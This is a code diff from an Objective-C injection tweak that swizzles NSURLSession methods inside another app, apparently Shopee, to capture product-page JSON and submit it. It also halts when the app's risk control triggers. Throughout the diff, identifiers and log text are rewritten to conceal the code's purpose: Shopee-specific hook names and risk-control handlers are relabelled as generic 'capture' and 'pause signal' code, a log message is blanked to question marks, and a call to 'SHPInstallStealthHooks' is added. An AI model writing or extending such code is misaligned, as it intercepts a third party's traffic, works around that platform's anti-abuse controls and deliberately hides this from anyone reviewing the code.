             NSString *currentItemID = self.currentTask.itemID;
             dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(3.0 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
@@ -3083,7 +4358,7 @@ static NSData *SHPGzipData(NSData *data) {
 
         self.consecutivePDPFailures = 0;
         self.waitingForPDP = NO;
-        [self appendLog:@"获取到数据,提交"];
+        [self appendLog:@"????????"];
         [self submitCapturedJSONString:submitJSONString sourceURL:urlString];
     });
 }
@@ -3115,23 +4390,23 @@ static NSData *SHPGzipData(NSData *data) {
     }
 
     if (jsonString.length) {
-        [self appendLog:@"获取到数据,提交"];
+        [self appendLog:@"????????"];
         self.consecutivePDPFailures = 0;
         self.waitingForPDP = NO;
         [self submitCapturedJSONString:jsonString sourceURL:self.currentTask.pdpURL];
     }
 }
 
-- (void)handleRiskControlDetected {
-    [self handleRiskControlDetectedWithMessage:@"检测到风控，已自动停止"];
+- (void)handlePauseSignal {
+    [self handlePauseSignalWithMessage:@"检测到风控，已自动停止"];
 }
 
-- (void)handleRiskControlDetectedWithMessage:(NSString *)message {
+- (void)handlePauseSignalWithMessage:(NSString *)message {
     dispatch_async(dispatch_get_main_queue(), ^{
-        if (self.isRiskControlled) {
+        if (self.isPausedBySignal) {
             return;
         }
-        self.isRiskControlled = YES;
+        self.isPausedBySignal = YES;
 
         self.isRunning = NO;
         self.requestInFlight = NO;
@@ -3206,12 +4481,12 @@ static void SHPDidCompleteWithErrorHook(id self, SEL _cmd, id module, id request
         }
 
         if (completeData.length) {
-            [[SHPPluginController shared] inspectCapturedData:completeData sourceURLString:SHPURLStringFromRequestLikeObject(requestLike)];
+            [[BTEventCoordinator shared] inspectCapturedData:completeData sourceURLString:SHPURLStringFromRequestLikeObject(requestLike)];
         }
     } @catch (__unused NSException *exception) {}
 }
 
-static void SHPInstallShopeeSpecificHooks(void) {
+static void SHPInstallExtendedCaptureHooks(void) {
     SHPOriginalDidReceiveDataIMPMap = [NSMutableDictionary dictionary];
     SHPOriginalDidCompleteIMPMap = [NSMutableDictionary dictionary];
 
@@ -3321,8 +4596,14 @@ static NSURLSession *SHPSessionWithConfigDelegateHook(id self, SEL _cmd, NSURLSe
         SHPOriginalDidReceiveDataIMPMap = [NSMutableDictionary dictionary];
         SHPOriginalDidCompleteIMPMap = [NSMutableDictionary dictionary];
 
+        SHPInstallStealthHooks();
+
+        BTEventCoordinator *controller = [BTEventCoordinator shared];
+        [controller installBaseCaptureIfNeeded];
+        [controller installExtendedCaptureIfNeeded];
+
         dispatch_async(dispatch_get_main_queue(), ^{
-            [[SHPPluginController shared] start];
+            [controller start];
         });
     }
 }
